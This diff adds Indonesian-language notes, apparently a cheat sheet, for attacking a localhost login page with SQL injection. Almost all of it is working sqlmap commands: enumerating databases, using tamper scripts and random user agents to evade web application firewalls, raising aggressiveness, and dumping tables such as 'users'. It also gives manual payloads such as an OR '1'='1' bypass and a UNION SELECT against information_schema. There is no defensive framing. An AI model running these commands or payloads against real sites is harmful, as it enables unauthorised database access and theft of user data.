@@ -1,0 +1,67 @@
+Coba gunakan tamper scripts untuk menghindari deteksi WAF:
+sqlmap -u "http://localhost/index.php?username=admin" --dbs --tamper=space2comment
+
+
+
+Atau gunakan user-agent acak agar tidak terdeteksi:
+sqlmap -u "http://localhost/index.php?username=admin" --dbs --random-agent
+
+
+Coba serang halaman lain yang tidak melakukan redirect.
+Gunakan opsi --ignore-redirects:
+sqlmap -u "http://localhost/index.php?username=admin" --dbs --ignore-redirects
+
+
+Jika SQLMap tidak menemukan injection dengan mode default, kamu bisa meningkatkan agresivitasnya:
+sqlmap -u "http://localhost/index.php?username=admin" --dbs --level=5 --risk=3
+
+
+
+Beberapa website menggunakan proteksi WAF (Web Application Firewall) yang bisa memblokir serangan SQL Injection. Kita bisa mencoba tamper scripts untuk menghindari deteksi.
+Coba jalankan:
+sqlmap -u "http://localhost/index.php?username=admin" --dbs --tamper=space2comment
+
+
+
+Atau pakai beberapa tamper scripts sekaligus:
+sqlmap -u "http://localhost/index.php?username=admin" --dbs --tamper=space2comment,charencode
+
+
+
+Jika kamu tidak tahu nama database, kamu bisa meminta SQLMap untuk mencarinya:
+sqlmap -u "http://localhost/index.php?username=admin" --dbs --threads=10
+
+
+Jika berhasil menemukan database, kamu bisa mengambil semua data dalam tabel:
+sqlmap -u "http://localhost/index.php?username=admin" -D nama_database --dump
+
+
+Atau jika tidak tahu nama tabelnya:
+sqlmap -u "http://localhost/index.php?username=admin" --tables
+
+
+Lalu dump tabel tertentu:
+sqlmap -u "http://localhost/index.php?username=admin" -D nama_database -T users --dump
+
+
+jika SQLMap gagal, kita bisa melakukan serangan manual dengan payload SQL Injection.
+
+🔹 Coba Masukkan di Browser
+Coba masukkan ini di URL langsung:
+http://localhost/index.php?username=admin' OR '1'='1' --
+
+Atau untuk melihat tabel:
+http://localhost/index.php?username=admin' UNION SELECT 1,2,3,4 FROM information_schema.tables --
+
+
+Jalankan SQLmap:
+bash
+python sqlmap.py -u "http://localhost/index.php?username=admin" --dbs --batch
+
+
+Jalankan perintah berikut untuk mengecek apakah website rentan:
+bash
+sqlmap -u "http://localhost/index.php?username=admin" --dbs --batch
+📌 -u = URL target
+📌 --dbs = Menampilkan database
+📌 --batch = Mode otomatis
